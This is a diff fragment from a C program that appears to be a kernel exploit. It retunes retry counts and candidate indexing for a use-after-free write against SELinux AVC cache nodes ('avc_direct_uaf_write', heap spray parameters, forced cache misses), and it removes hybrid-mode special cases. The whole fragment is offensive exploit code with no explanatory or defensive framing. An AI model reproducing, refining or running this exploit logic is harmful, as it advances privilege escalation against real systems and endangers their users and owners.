@@ -3765,10 +3765,11 @@ int main(int argc, char **argv) {
          *   2 = percan (per-candidate retry with R)
          *   3 = classic (single node, upstream style)
          * In hybrid mode (--avc-schedule) every scheduled entry gets its
-         * own fresh AVC candidate(s): a failed stage invalidates the key
-         * fields (ssid/tsid) of every candidate it received, so the next B
+         * own fresh AVC candidate(s) and runs the same mode logic as a
+         * standalone mode: a failed stage invalidates the key fields
+         * (ssid/tsid) of every candidate it received, so the next B
          * trigger misses the cache and allocates a new avc_node at a new
-         * address.  Candidates are never cached, reused, or rotated. */
+         * address.  Candidates are never cached or reused. */
         {
             int rep_n = (int)(rb.ncand > 8 ? 8 : rb.ncand);
             int cur_mode = avc_mode;
@@ -3823,11 +3824,9 @@ int main(int argc, char **argv) {
 
             if (cur_mode == 0) {
                 /* newest: target the newest fresh candidate only. */
-                int ci = hybrid
-                    ? (rep_n - 1)
-                    : (rep_n - 1 - (round % rep_n));
+                int ci = rep_n - 1 - (round % rep_n);
                 int wfail = 0;
-                int tries = hybrid ? 1 : 4;
+                int tries = 4;
 
                 for (int t = 0; t < tries && !avc_ok; t++) {
                     if (avc_direct_uaf_write(rb.cand[ci] + 28, spray_n,
@@ -3877,7 +3876,7 @@ int main(int argc, char **argv) {
                 }
             } else if (cur_mode == 2) {
                 int wfail = 0;
-                int tries = hybrid ? 1 : 2;
+                int tries = 2;
                 int ci0 = rep_n - 1;
                 for (int k = 0; k < rep_n && !avc_ok && !wfail; k++) {
                     int ci = (ci0 - k + rep_n) % rep_n;
@@ -3906,7 +3905,7 @@ int main(int argc, char **argv) {
                 if (wfail)
                     break;
             } else {
-                int ci = hybrid ? (rep_n - 1) : 0;
+                int ci = 0;
                 if (avc_direct_uaf_write(rb.cand[ci] + 28, spray_n,
                                      spread_ms) < 0) {
                     fprintf(stderr, "[-] avc: UAF write failed\n");
